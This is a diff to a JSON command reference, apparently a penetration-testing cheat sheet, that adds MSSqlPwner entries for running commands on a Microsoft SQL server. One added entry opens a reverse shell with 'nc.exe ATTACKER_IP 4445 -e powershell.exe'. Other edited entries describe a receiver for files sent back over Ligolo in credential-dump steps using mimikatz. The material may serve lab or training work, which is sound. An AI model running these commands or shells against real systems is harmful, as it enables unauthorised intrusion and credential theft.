@@ -5963,6 +5963,14 @@
     "useWhen": "the helper is unavailable"
    },
    {
+    "cmd": "mssqlpwner '<DOMAIN>'/'<USER>':'<PASS>'@$IP -windows-auth interactive",
+    "explanation": "Kali: opens a MSSqlPwner prompt. Run one command at a time, in double quotes: exec \"whoami /priv\". Without the quotes it keeps only the first word and says nothing. This is not a live shell; use the callback below for that.",
+    "section": "COMMAND EXECUTION",
+    "route": "1 · Sysadmin",
+    "fallback": true,
+    "useWhen": "mssqlclient cannot run xp_cmdshell; if exec fails too, try exec -command-execution-method sp_oacreate \"whoami\""
+   },
+   {
     "cmd": "xp_cmdshell whoami && whoami /priv",
     "explanation": "At SQL>: record the Windows service identity and privileges. SeImpersonatePrivilege is a lead for the Windows privilege escalation card; this is not yet SYSTEM.",
     "section": "VERIFY HOST ACCESS",
@@ -6022,6 +6030,14 @@
     "route": "1 · Sysadmin",
     "workflow": true,
     "callback": true
+   },
+   {
+    "cmd": "exec \"C:\\Users\\Public\\nc.exe ATTACKER_IP 4445 -e powershell.exe\"",
+    "explanation": "At the MSSqlPwner prompt: same callback, using the listener and the nc.exe already uploaded in the steps above. Keep the double quotes. Use -e cmd.exe for a cmd shell.",
+    "section": "OPTIONAL · INTERACTIVE SHELL",
+    "route": "1 · Sysadmin",
+    "fallback": true,
+    "useWhen": "you are working from mssqlpwner instead of mssqlclient"
    },
    {
     "cmd": "enum_impersonate",
@@ -22340,7 +22356,7 @@
    },
    {
     "cmd": "cd ~/evil && python3 ~/atlas-wt/v10-integration/scripts/atlas-upload-server.py",
-    "explanation": "Kali: keep your existing 8081 download server running. In a second terminal, run this receiver from ~/evil for files sent back over Ligolo port 8082.",
+    "explanation": "Kali: keep your 8081 download server running. In a second terminal, run this receiver for files sent back over Ligolo. It asks for a port: Enter keeps 8082. If you pick another, use the same number in the Ligolo listener and in the upload command.",
     "section": "DUMP",
     "route": "A shell on the box",
     "method": "avsafe",
@@ -22452,7 +22468,7 @@
    },
    {
     "cmd": "cd ~/evil && python3 ~/atlas-wt/v10-integration/scripts/atlas-upload-server.py",
-    "explanation": "Kali: keep your existing 8081 download server running. In a second terminal, run this receiver from ~/evil for files sent back over Ligolo port 8082.",
+    "explanation": "Kali: keep your 8081 download server running. In a second terminal, run this receiver for files sent back over Ligolo. It asks for a port: Enter keeps 8082. If you pick another, use the same number in the Ligolo listener and in the upload command.",
     "section": "DUMP",
     "route": "A shell on the box",
     "method": "mimikatz",
